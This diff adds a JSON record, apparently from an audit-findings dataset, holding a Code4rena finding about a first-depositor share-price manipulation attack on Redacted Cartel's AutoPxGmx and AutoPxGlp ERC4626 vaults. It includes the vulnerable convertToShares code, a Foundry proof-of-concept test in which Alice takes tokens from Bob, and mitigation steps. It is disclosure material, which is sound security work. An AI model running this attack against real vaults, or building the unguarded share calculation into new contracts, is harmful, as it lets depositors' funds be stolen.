@@ -1,0 +1,219 @@
+{
+  "assignment": {
+    "category": "vault_yield",
+    "modes": [
+      "direct"
+    ],
+    "rule_ids": [
+      "vault_yield.first_depositor"
+    ],
+    "subcategory": "first_depositor"
+  },
+  "finding": {
+    "auditfirm_id": "2",
+    "auditfirms_auditfirm": {
+      "logo_square": "code4rena_square.png",
+      "name": "Code4rena"
+    },
+    "bookmarked": false,
+    "content": "\n<https://github.com/code-423n4/2022-11-redactedcartel/blob/03b71a8d395c02324cb9fdaf92401357da5b19d1/src/vaults/PirexERC4626.sol#L156-L165>\n\n<https://github.com/code-423n4/2022-11-redactedcartel/blob/03b71a8d395c02324cb9fdaf92401357da5b19d1/src/vaults/PirexERC4626.sol#L167-L176>\n\n### Impact\n\npxGMX and pxGLP tokens can be stolen from depositors in `AutoPxGmx` and `AutoPxGlp` vaults by manipulating the price of a share.\n\n### Proof of Concept\n\nERC4626 vaults are subject to a share price manipulation attack that allows an attacker to steal underlying tokens from other depositors (this is a [known issue](https://github.com/transmissions11/solmate/issues/178) of Solmate's ERC4626 implementation). Consider this scenario (this is applicable to `AutoPxGmx` and `AutoPxGlp` vaults):\n\n1.  Alice is the first depositor of the `AutoPxGmx` vault;\n2.  Alice deposits 1 wei of pxGMX tokens;\n3.  in the `deposit` function ([PirexERC4626.sol#L60](https://github.com/code-423n4/2022-11-redactedcartel/blob/03b71a8d395c02324cb9fdaf92401357da5b19d1/src/vaults/PirexERC4626.sol#L60)), the amount of shares is calculated using the `previewDeposit` function:\n\n    ```solidity\n    function previewDeposit(uint256 assets)\n        public\n        view\n        virtual\n        returns (uint256)\n    {\n        return convertToShares(assets);\n    }\n\n    function convertToShares(uint256 assets)\n        public\n        view\n        virtual\n        returns (uint256)\n    {\n        uint256 supply = totalSupply; // Saves an extra SLOAD if totalSupply is non-zero.\n\n        return supply == 0 ? assets : assets.mulDivDown(supply, totalAssets());\n    }\n    ```\n\n4.  Since Alice is the first depositor (totalSupply is 0), she gets 1 share (1 wei);\n5.  Alice then *sends* 9999999999999999999 pxGMX tokens (10e18 - 1) to the vault;\n6.  The price of 1 share is 10 pxGMX tokens now: Alice is the only depositor in the vault, she's holding 1 wei of shares, and the balance of the pool is 10 pxGMX tokens;\n7.  Bob deposits 19 pxGMX tokens and gets only 1 share due to the rounding in the `convertToShares` function: `19e18 * 1 / 10e18 == 1`;\n8.  Alice redeems her share and gets a half of the deposited assets, 14.5 pxGMX tokens (less the withdrawal fee);\n9.  Bob redeems his share and gets only 14.5 pxGMX (less the withdrawal fee), instead of the 19 pxGMX he deposited.\n\n```solidity\n// test/AutoPxGmx.t.sol\nfunction testSharePriceManipulation_AUDIT() external {\n    address alice = address(0x31337);\n    address bob = address(0x12345);\n    vm.label(alice, \"Alice\");\n    vm.label(bob, \"Bob\");\n\n    // Resetting the withdrawal fee for cleaner amounts.\n    autoPxGmx.setWithdrawalPenalty(0);\n\n    vm.startPrank(address(pirexGmx));        \n    pxGmx.mint(alice, 10e18);\n    pxGmx.mint(bob, 19e18);\n    vm.stopPrank();\n\n    vm.startPrank(alice);\n    pxGmx.approve(address(autoPxGmx), 1);\n    // Alice deposits 1 wei of pxGMX and gets 1 wei of shares.\n    autoPxGmx.deposit(1, alice);\n    // Alice sends 10e18-1 of pxGMX and sets the price of 1 wei of shares to 10e18 pxGMX.\n    pxGmx.transfer(address(autoPxGmx), 10e18-1);\n    vm.stopPrank();\n\n    vm.startPrank(bob);\n    pxGmx.approve(address(autoPxGmx), 19e18);\n    // Bob deposits 19e18 of pxGMX and gets 1 wei of shares due to rounding and the price manipulation.\n    autoPxGmx.deposit(19e18, bob);\n    vm.stopPrank();\n\n    // Alice and Bob redeem their shares.           \n    vm.prank(alice);\n    autoPxGmx.redeem(1, alice, alice);\n    vm.prank(bob);\n    autoPxGmx.redeem(1, bob, bob);\n\n    // Alice and Bob both got 14.5 pxGMX.\n    // But Alice deposited 10 pxGMX and Bob deposited 19 pxGMX \u2013 thus, Alice stole pxGMX tokens from Bob.\n    // With withdrawal fees enabled, Alice would've been penalized more than Bob\n    // (14.065 pxGMX vs 14.935 pxGMX tokens withdrawn, respectively),\n    // but Alice would've still gotten more pxGMX that she deposited.\n    assertEq(pxGmx.balanceOf(alice), 14.5e18);\n    assertEq(pxGmx.balanceOf(bob), 14.5e18);\n}\n```\n\n### Recommended Mitigation Steps\n\nConsider either of these options:\n\n1.  In the `deposit` function of `PirexERC4626`, consider requiring a reasonably high minimal amount of assets during first deposit. The amount needs to be high enough to mint many shares to reduce the rounding error and low enough to be affordable to users.\n2.  On the first deposit, consider minting a fixed and high amount of shares, irrespective of the deposited amount.\n3.  Consider seeding the pools during deployment. This needs to be done in the deployment transactions to avoid front-running attacks. The amount needs to be high enough to reduce the rounding error.\n4.  Consider sending first 1000 wei of shares to the zero address. This will significantly increase the cost of the attack by forcing an attacker to pay 1000 times of the share price they want to set. For a well-intended user, 1000 wei of shares is a negligible amount that won't diminish their share significantly.\n\n**[Picodes (judge) increased severity to High](https://github.com/code-423n4/2022-11-redactedcartel-findings/issues/275)** \n\n**[kphed (Redacted Cartel) confirmed](https://github.com/code-423n4/2022-11-redactedcartel-findings/issues/407)** \n\n***\n\n",
+    "contest_id": "183",
+    "contest_link": "https://code4rena.com/contests/2022-11-redacted-cartel-contest",
+    "contest_prize_txt": "$90,500 USDC",
+    "finders_count": 26,
+    "firm_logo_square": "code4rena_square.png",
+    "firm_name": "Code4rena",
+    "general_score": 5,
+    "github_link": "https://github.com/code-423n4/2022-11-redactedcartel-findings/issues/275",
+    "id": "6036",
+    "impact": "HIGH",
+    "issues_issue_finders": [
+      {
+        "wardens_warden": {
+          "handle": "gogo"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "ladboy233"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "xiaoming90"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xSmartContract"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "koxuan"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "HE1M"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "peanuts"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "carrotsmuggler"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "pashov"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "rbserver"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "joestakey"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Lambda"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "KingNFT"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "cccz"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Koolex"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "yongskiws"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "hl_"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "0xLad"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "8olidity"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "__141345__"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "Jeiwan"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "JohnSmith"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "unforgiven"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "rvierdiiev"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "seyni"
+        }
+      },
+      {
+        "wardens_warden": {
+          "handle": "R2"
+        }
+      }
+    ],
+    "issues_issuetagscore": [
+      {
+        "tags_tag": {
+          "title": "First Depositor Issue"
+        }
+      }
+    ],
+    "kind": "GIT",
+    "pdf_link": "",
+    "pdf_page_from": 0,
+    "protocol_id": "97",
+    "protocol_name": "Redacted Cartel",
+    "protocols_protocol": {
+      "name": "Redacted Cartel",
+      "protocols_protocolcategoryscore": [
+        {
+          "protocols_protocolcategory": {
+            "title": "Dexes"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "CDP"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Yield"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Cross Chain"
+          },
+          "score": 0.5
+        },
+        {
+          "protocols_protocolcategory": {
+            "title": "Staking Pool"
+          },
+          "score": 0.5
+        }
+      ]
+    },
+    "quality_score": 5,
+    "read": false,
+    "report_date": {},
+    "slug": "h-05-underlying-assets-stealing-in-autopxgmx-and-autopxglp-via-share-price-manipulation-code4rena-redacted-cartel-redacted-cartel-contest-git",
+    "source_link": "https://code4rena.com/reports/2022-11-redactedcartel",
+    "sponsor_link": "https://twitter.com/redactedcartel",
+    "sponsor_name": "Redacted Cartel",
+    "summary": "\nThis bug report is about a share price manipulation attack in ERC4626 vaults that can allow an attacker to steal underlying tokens from other depositors. In this scenario, Alice is the first depositor of the AutoPxGmx vault and deposits 1 wei of pxGMX tokens. Alice then sends 9999999999999999999 pxGMX tokens (10e18 - 1) to the vault, thus setting the price of 1 share to 10 pxGMX tokens. Bob then deposits 19 pxGMX tokens and gets only 1 share due to the rounding in the convertToShares function. When Alice and Bob redeem their shares, Alice gets 14.5 pxGMX tokens (less the withdrawal fee) and Bob gets 14.5 pxGMX tokens (less the withdrawal fee) instead of the 19 pxGMX he deposited.\n\nThe recommended mitigation steps for this issue include: considering a reasonably high minimal amount of assets during first deposit, minting a fixed and high amount of shares on the first deposit, seeding the pools during deployment, and sending the first 1000 wei of shares to the zero address. These steps can help reduce the rounding error and the cost of the attack.",
+    "title": "[H-05] Underlying assets stealing in `AutoPxGmx` and `AutoPxGlp` via share price manipulation"
+  }
+}
